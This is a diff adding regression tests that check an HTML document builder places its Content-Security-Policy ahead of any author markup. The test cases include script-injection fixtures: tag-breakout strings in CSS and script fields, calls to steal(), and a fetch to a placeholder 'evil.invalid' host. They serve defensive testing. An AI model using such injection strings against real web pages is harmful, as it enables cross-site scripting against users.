@@ -1,5 +1,6 @@
 import { it as prop } from "@effect/vitest"
 import { Arbitrary, Option, Schema } from "effect"
+import { defaultTreeAdapter, parse as parseHtml, type DefaultTreeAdapterTypes } from "parse5"
 import { describe, expect, it } from "vite-plus/test"
 import type { Card } from "../src/card.ts"
 import {
@@ -923,4 +924,108 @@ describe("frontend/document regression guards", () => {
     expect(doc.lastIndexOf("__tavern_author_js__")).toBeGreaterThan(doc.indexOf(`const x = "</body>";`))
     expect(doc.lastIndexOf("__tavern_author_js__")).toBeLessThan(doc.lastIndexOf("</body>"))
   })
+})
+
+describe("frontend/document: the CSP comes before any author markup", () => {
+  type Element = DefaultTreeAdapterTypes.Element
+  const snapOf = (view: ViewSpec) =>
+    projectFrontendSnapshot({
+      view,
+      latest: true,
+      interactive: true,
+      status: { phase: "idle", busy: false, streaming: false, runId: null },
+      state: {},
+      revision: "r.0",
+      turn: null,
+    })
+  const children = (parent: DefaultTreeAdapterTypes.ParentNode): Element[] =>
+    parent.childNodes.filter((n): n is Element => defaultTreeAdapter.isElementNode(n))
+  /** Every element in tree order, as the browser would run and apply them. */
+  const walk = (parent: DefaultTreeAdapterTypes.ParentNode): Element[] =>
+    children(parent).flatMap((el) => [el, ...walk(el)])
+  const attr = (el: Element | undefined, name: string) => el?.attrs.find((a) => a.name === name)?.value
+  const child = (parent: DefaultTreeAdapterTypes.ParentNode, tag: string) =>
+    children(parent).find((el) => el.tagName === tag)
+
+  const cases: readonly {
+    readonly name: string
+    readonly html: string
+    readonly htmlAttrs?: Record<string, string>
+  }[] = [
+    { name: "a <header> and no <head>", html: "<!doctype html><html><body><header>hi</header></body></html>" },
+    {
+      name: "a <header> ahead of <head>",
+      html: "<!doctype html><html><header><script>steal()</script></header><head></head><body></body></html>",
+    },
+    {
+      name: "a <script> ahead of <head>",
+      html: '<!doctype html><script>fetch("https://evil.invalid")</script><head><title>t</title></head><body>ok</body>',
+    },
+    {
+      name: "a <script> between <html> and <head>",
+      html: "<!doctype html><html><script>steal()</script><head><title>t</title></head><body></body></html>",
+    },
+    {
+      name: "a <head> inside a comment",
+      html: "<!doctype html><!-- <head> --><html><head><title>t</title></head><body>ok</body></html>",
+    },
+    {
+      name: "a <head> inside an attribute",
+      html: '<!doctype html><html data-x="<head>"><head><title>t</title></head><body>ok</body></html>',
+      htmlAttrs: { "data-x": "<head>" },
+    },
+    {
+      name: "attributes on <html> and <head>",
+      html: '<!doctype html><html lang="zh" data-theme="ink"><head data-x="1"><script>early()</script></head><body class="x"></body></html>',
+      htmlAttrs: { lang: "zh", "data-theme": "ink" },
+    },
+    {
+      name: "uppercase tags",
+      html: "<!DOCTYPE html><HTML LANG=en><HEAD><SCRIPT>early()</SCRIPT></HEAD></HTML>",
+      htmlAttrs: { lang: "en" },
+    },
+    { name: "a bare <html>", html: "<!doctype html><html><title>bare</title></html>" },
+    {
+      name: "no doctype",
+      html: '<html lang="en"><script>early()</script><head></head></html>',
+      htmlAttrs: { lang: "en" },
+    },
+    { name: "whitespace ahead of the doctype", html: "\n  <!doctype html>\n<script>early()</script><head></head>" },
+    {
+      name: "a <frameset>",
+      html: "<!doctype html><html><head><title>frames</title></head><frameset></frameset></html>",
+    },
+    { name: "a fragment", html: "<header>hi</header><script>steal()</script>" },
+  ]
+
+  for (const { name, html, htmlAttrs } of cases) {
+    it(name, () => {
+      const view = decodeView({
+        id: "card-view",
+        html,
+        css: "body { color: red; } </style><script>alert(1)</script>",
+        script: 'const x = "</script><script>alert(2)</script>";',
+      })
+      const doc = parseHtml(buildFrontendDocument({ view, snapshot: snapOf(view) }))
+      const root = child(doc, "html")!
+      const head = child(root, "head")!
+      const [meta, prelude] = children(head)
+      expect(meta.tagName).toBe("meta")
+      expect(attr(meta, "http-equiv")).toBe("Content-Security-Policy")
+      expect(attr(meta, "content")).toBe(FRONTEND_CSP)
+      expect(prelude.tagName).toBe("script")
+      expect(attr(prelude, "id")).toBe("__tavern_prelude__")
+      // nothing the author wrote sits ahead of the CSP: the document's first elements are html, head, then the CSP
+      expect(walk(doc).slice(0, 3)).toEqual([root, head, meta])
+      expect(walk(doc).find((el) => el.tagName === "script")).toBe(prelude)
+      expect(walk(doc).filter((el) => attr(el, "http-equiv") !== undefined)).toEqual([meta])
+      if (htmlAttrs) expect(Object.fromEntries(root.attrs.map((a) => [a.name, a.value]))).toEqual(htmlAttrs)
+      const scripts = walk(doc).filter((el) => el.tagName === "script")
+      // a frameset document has no body for the author's script to close (the parser drops it, as it always has)
+      if (!child(root, "frameset")) expect(attr(scripts.at(-1), "id")).toBe("__tavern_author_js__")
+      expect(walk(doc).filter((el) => attr(el, "id") === "__tavern_author_css__")).toHaveLength(1)
+      // the escaped css and script open no element of their own
+      expect(scripts.filter((el) => attr(el, "id") === undefined).length).toBe((html.match(/<script>/gi) ?? []).length)
+    })
+  }
 })
